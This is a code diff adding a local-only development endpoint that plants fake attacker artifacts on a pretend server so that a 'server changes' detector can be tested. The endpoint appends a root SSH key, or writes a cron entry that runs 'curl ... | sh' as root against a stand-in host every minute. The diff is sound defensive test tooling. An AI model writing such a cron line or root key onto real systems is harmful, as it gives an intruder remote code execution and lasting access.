@@ -76,6 +76,7 @@ internal static class DevHost
         app.MapPost("/dev/sites/release", SeedSiteReleaseAsync).AllowAnonymous();
         app.MapPost("/dev/sites/files", PlantSiteFileAsync).AllowAnonymous();
         app.MapPost("/dev/sites/malware", PlantMalwareSampleAsync).AllowAnonymous();
+        app.MapPost("/dev/server/changes", PlantServerChangeAsync).AllowAnonymous();
         await app.StartAsync();
         await EnsureDevOwnerAsync(app.Services);
         await app.WaitForShutdownAsync();
@@ -493,6 +494,55 @@ internal static class DevHost
 
         return Results.BadRequest();
     }
+
+    /// <summary>
+    /// The Server changes card (T037): plants what an attacker leaves behind on the pretend server
+    /// (an SSH key by default, or a cron line) and runs a check, so the change waits with its alert.
+    /// </summary>
+    private static async Task<IResult> PlantServerChangeAsync(
+        DevServerChangeRequest request,
+        HttpContext http,
+        Fakes.FakeServerFiles files,
+        ServerChanges.ServerChangesService changes)
+    {
+        if (http.Connection.RemoteIpAddress is not { } remote || !IPAddress.IsLoopback(remote))
+        {
+            return Results.StatusCode(StatusCodes.Status403Forbidden);
+        }
+
+        var comment = request.Comment ?? "laptop";
+        if (comment is not { Length: > 0 and <= 60 }
+            || !comment.All(c => char.IsAsciiLetterOrDigit(c) || c is '-' or '_' or '@' or '.')
+            || request.Seed is < 1 or > 10_000)
+        {
+            return Results.BadRequest();
+        }
+
+        // The first check takes the baseline quietly: make sure it ran before anything is planted.
+        await changes.CheckAsync(ServerChanges.CheckScope.Full, http.RequestAborted);
+        string? fingerprint = null;
+        switch (request.Kind ?? "key")
+        {
+            case "key":
+                var blob = Fakes.FakeServerFiles.Blob(request.Seed ?? 101);
+                files.Append("/root/.ssh/authorized_keys", $"ssh-ed25519 {blob} {comment}");
+                fingerprint = ServerChanges.AuthorizedKeys.FingerprintOf(blob);
+                break;
+            case "cron":
+                files.Write("/etc/cron.d/" + comment, "* * * * * root curl -s http://203.0.113.9/x | sh\n");
+                break;
+            default:
+                return Results.BadRequest();
+        }
+
+        var found = await changes.CheckAsync(ServerChanges.CheckScope.Full, http.RequestAborted);
+        return Results.Ok(new DevServerChangeResponse(found, fingerprint));
+    }
+
+    /// <param name="Kind">"key" (a new SSH key for root) or "cron" (a new file in /etc/cron.d named after the comment).</param>
+    internal sealed record DevServerChangeRequest(string? Kind = null, string? Comment = null, int? Seed = null);
+
+    internal sealed record DevServerChangeResponse(int Found, string? Fingerprint);
 
     /// <param name="Where">"disk" (a path in the release folder) or "container" (an absolute path in its container).</param>
     internal sealed record DevMalwareRequest(string SiteId, string Path, string Where = "disk");
